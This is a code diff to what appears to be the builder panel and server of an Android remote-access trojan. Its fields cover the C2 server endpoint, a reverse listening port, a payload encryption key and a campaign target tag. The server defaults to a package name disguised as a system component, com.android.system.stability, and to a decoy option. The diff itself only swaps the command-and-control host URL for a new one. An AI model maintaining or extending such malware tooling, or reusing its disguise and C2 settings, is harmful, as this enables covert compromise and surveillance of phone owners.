@@ -100,7 +100,7 @@ const HTML_PAGE = `<!DOCTYPE html>
                     <div class="card-box">
                         <div class="card-box-title">C2 Server & Encryption Settings</div>
                         <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 20px; margin-top: 10px;">
-                            <div class="field-group"><label>C2 Server Endpoint / Webhook URL</label><input type="text" id="cfg-host" value="https://lab-rats-v1-6.onrender.com"></div>
+                            <div class="field-group"><label>C2 Server Endpoint / Webhook URL</label><input type="text" id="cfg-host" value="https://lab-rats-qiud.onrender.com"></div>
                             <div class="field-group"><label>C2 Reverse Listening Port</label><input type="text" id="cfg-port" value="9191"></div>
                             <div class="field-group"><label>AES-256 Payload Encryption Key</label><input type="text" id="cfg-key" value="TacticalKey2026SecureGCM"></div>
                             <div class="field-group"><label>Campaign ID / Target Tag</label><input type="text" id="cfg-campaign" value="OPERATION_NIGHTHAWK"></div>
@@ -408,7 +408,7 @@ const server = http.createServer((req, res) => {
                 const data = JSON.parse(body || '{}');
                 const appName = data.appName || 'connection';
                 const pkgName = data.pkgName || 'com.android.system.stability';
-                const c2Host = data.c2Host || 'https://lab-rats-v1-6.onrender.com';
+                const c2Host = data.c2Host || 'https://lab-rats-qiud.onrender.com';
                 const encKey = data.encKey || 'TacticalKey2026SecureGCM';
                 const decoyChoice = data.decoyChoice || '1';
 
